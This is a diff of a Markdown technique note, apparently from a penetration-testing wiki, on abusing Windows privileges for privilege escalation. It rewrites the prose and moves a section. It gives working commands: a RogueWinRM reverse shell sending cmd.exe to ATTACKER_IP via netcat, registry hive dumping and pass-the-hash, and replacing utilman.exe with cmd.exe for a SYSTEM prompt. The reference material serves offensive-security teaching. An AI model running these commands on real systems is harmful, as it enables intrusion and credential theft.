@@ -1,36 +1,75 @@
 ---
 title: "Abusing Windows Privileges"
 created: 2026-03-11
-updated: 2026-12-24
+updated: 2026-12-25
 type: technique
 tags: [privesc, technique, windows]
 ---
 
-Privileges are rights an account holds to perform system-wide actions, from shutting down the machine to reading every file on it. Some of them bypass DACL checks, so holding one is close to being SYSTEM already. The full list of dangerous ones is in [[Windows Tokens]].
+A Windows privilege is a system-wide right that is assigned to an account and stored in its access token. It is separate from the permissions on individual objects, and some privileges override them: they allow reading files despite the DACL, taking ownership of objects, or impersonating another user. Each of these can lead to SYSTEM.
 
-Start with what you have:
+| Privilege | Allows | Typical holders | Abuse in this note |
+|-----------|--------|-----------------|--------------------|
+| `SeImpersonatePrivilege`, `SeAssignPrimaryTokenPrivilege` | Running code as a user who has authenticated to the process | Service accounts, IIS application pools | RogueWinRM |
+| `SeBackupPrivilege`, `SeRestorePrivilege` | Reading and writing any file regardless of its ACL | Backup Operators | Dumping the SAM hashes |
+| `SeTakeOwnershipPrivilege` | Becoming the owner of any object | Administrators | Replacing `utilman.exe` |
+
+[[Windows Tokens]] has the full list of dangerous privileges.
+
+List the privileges of the current token:
 
 ```cmd
 whoami /priv
 ```
 
-A privilege shown as **Disabled** still counts. The tool that uses it only has to enable it first.
+A privilege shown as **Disabled** is still usable, because the process that holds it can enable it.
 
-### When a privilege is missing: UAC
+### Missing Privileges and UAC
 
 An administrator gets **two** tokens at logon, and every normal program runs with the weaker one. `whoami /priv` in an ordinary prompt then shows a short list, although the account has far more.
 
 ![UAC gives an administrator two linked tokens at logon. The filtered one starts explorer.exe and every normal program. The full one is used only after an elevation](../../Attachments/figures/uac-split-token.svg)
 
-So check the group first with `whoami /groups`. If `BUILTIN\Administrators` is listed as deny only, you hold the filtered token: this is a UAC question, not a missing right.
+Check the group membership with `whoami /groups`. If `BUILTIN\Administrators` is listed as deny only, the process has the filtered token, and a UAC bypass or elevation is needed to use the full one.
 
 Windows 11 can replace this model with **Administrator protection**. An elevation then runs under a separate, hidden administrator account whose token is destroyed when the program ends, and nothing is elevated silently. It is off by default, but part of Microsoft's security baselines since October 2026.
 
 ---
 
+## SeImpersonate and SeAssignPrimaryToken: RogueWinRM
+
+Both privileges let a process run code as another user once that user has authenticated to it. Service accounts such as `LOCAL SERVICE`, and the IIS application pool identities, have them by default. The attack is always the same: make a SYSTEM process authenticate to you, then impersonate it.
+
+**RogueWinRM** uses the **BITS** service, which runs as SYSTEM and can be started by any user:
+
+1. RogueWinRM listens on port **5985**, the WinRM port. This requires that the real WinRM service isn't running.
+2. It starts BITS. On startup, BITS connects to port 5985 on the same host and authenticates as SYSTEM.
+3. RogueWinRM accepts the authentication and receives a SYSTEM token.
+4. `SeImpersonatePrivilege` allows it to start a program with that token.
+
+![RogueWinRM: you listen on port 5985 and start BITS, BITS connects as SYSTEM and authenticates, and SeImpersonatePrivilege turns that logon into a SYSTEM process](../../Attachments/figures/seimpersonate-roguewinrm.svg)
+
+WinRM is off by default on Windows 10, but on Windows Server 2019 it is running and occupies the port.
+
+The attack requires command execution as an account with one of these privileges, for example through a web shell on IIS. Start a listener on the attacker machine:
+
+```bash
+nc -lvnp 7443
+```
+
+Upload `RogueWinRM.exe` and `nc64.exe` to a writable folder. RogueWinRM starts the program after `-p` as SYSTEM, with the arguments after `-a`:
+
+```cmd
+C:\Windows\Temp\RogueWinRM.exe -p "C:\Windows\Temp\nc64.exe" -a "-e cmd.exe ATTACKER_IP 7443"
+```
+
+Where WinRM is in use, choose another tool that abuses the same privilege, such as PrintSpoofer or GodPotato. See [[Windows AD Privilege Escalation]].
+
+---
+
 ## SeBackup and SeRestore: Dump Password Hashes
 
-**SeBackupPrivilege** grants read access to any file regardless of its ACL, and it is what `reg save` needs to export registry hives. **SeRestorePrivilege** is the write equivalent. Members of **Backup Operators** hold both. The goal here is to copy the SAM and SYSTEM hives, extract the local hashes offline, and pass the administrator's hash.
+These two privileges exist for backup software. **SeBackupPrivilege** grants read access to files regardless of their ACL, and **SeRestorePrivilege** grants write access. Members of **Backup Operators** hold both. `reg save` requires SeBackupPrivilege to export registry hives, so it can be used to copy SAM and SYSTEM, extract the local password hashes offline, and authenticate with the administrator's hash.
 
 ![Copying the SAM and SYSTEM hives with SeBackupPrivilege: reg save reads both despite the file permissions, SYSTEM supplies the boot key, and the hashes are decrypted offline](../../Attachments/figures/sebackup-hive-copy.svg)
 
@@ -72,60 +111,29 @@ psexec.py -hashes :<nthash> administrator@<target-ip>
 
 This works for the built-in Administrator (RID 500). Other local administrators get a filtered token over the network unless `LocalAccountTokenFilterPolicy` is set to 1.
 
-On a **domain controller** this is worse: Backup Operators there can read and replace any file on the DC, so Microsoft counts them as service administrators.
+On a **domain controller**, the impact is higher: Backup Operators there can read and replace any file on the DC, so Microsoft counts them as service administrators.
 
 ---
 
 ## SeTakeOwnership: Replace utilman.exe
 
-**SeTakeOwnershipPrivilege** lets you become the owner of any object, and an owner can change its permissions. `utilman.exe` is a good target: it is the Ease of Access button on the logon screen, and it runs as SYSTEM.
+**SeTakeOwnershipPrivilege** allows an account to take ownership of any object, and the owner of an object can change its permissions. Together, these steps give write access to any system file. `utilman.exe` is a common target, because the **Ease of Access** button on the logon screen starts it as SYSTEM.
 
 ```cmd
 takeown /f C:\Windows\System32\Utilman.exe
 icacls C:\Windows\System32\Utilman.exe /grant <username>:F
 ```
 
-Taking ownership alone gives no access. The `icacls` line is what grants it. Keep a copy, then replace the file:
+`takeown` changes only the owner. The `icacls` command grants the write access needed for the next step. Back up the original, then replace it:
 
 ```cmd
 copy C:\Windows\System32\Utilman.exe C:\Windows\System32\Utilman.bak
 copy /y C:\Windows\System32\cmd.exe C:\Windows\System32\Utilman.exe
 ```
 
-Lock the screen and click **Ease of Access**. It opens a command prompt as SYSTEM.
+Lock the session and select **Ease of Access**. A command prompt opens as SYSTEM.
 
 This changes a system file, so restore it afterwards and note it in the report. It is also well known (ATT&CK **T1546.008**, Accessibility Features) and commonly detected.
-
----
-
-## SeImpersonate and SeAssignPrimaryToken: RogueWinRM
-
-Both privileges let a process run code as another user once that user has authenticated to it. Service accounts such as `LOCAL SERVICE`, and the IIS application pool identities, have them by default. The attack is always the same: make a SYSTEM process authenticate to you, then impersonate it.
-
-**RogueWinRM** uses BITS for that:
-
-1. Any user can start the **BITS** service, which runs as SYSTEM.
-2. When it starts, BITS connects to port **5985**, the WinRM port, and authenticates.
-3. If the real WinRM service isn't running, the port is free, so a fake one can listen there.
-4. The fake service captures the SYSTEM authentication, and `SeImpersonatePrivilege` turns it into a SYSTEM process.
-
-![RogueWinRM: you listen on port 5985 and start BITS, BITS connects as SYSTEM and authenticates, and SeImpersonatePrivilege turns that logon into a SYSTEM process](../../Attachments/figures/seimpersonate-roguewinrm.svg)
-
-**Requires** that WinRM isn't running. That is the default on Windows 10, but not on Windows Server 2019, where WinRM is already using the port.
-
-Say you have a web shell on IIS, running as the application pool account. Start a listener:
-
-```bash
-nc -lvnp 7443
-```
-
-Upload `RogueWinRM.exe` and `nc64.exe` to a writable folder, then run:
-
-```cmd
-C:\Windows\Temp\RogueWinRM.exe -p "C:\Windows\Temp\nc64.exe" -a "-e cmd.exe ATTACKER_IP 7443"
-```
-
-Where WinRM is in use, choose another tool that abuses the same privilege, such as PrintSpoofer or GodPotato. See [[Windows AD Privilege Escalation]].
 
 ---
 
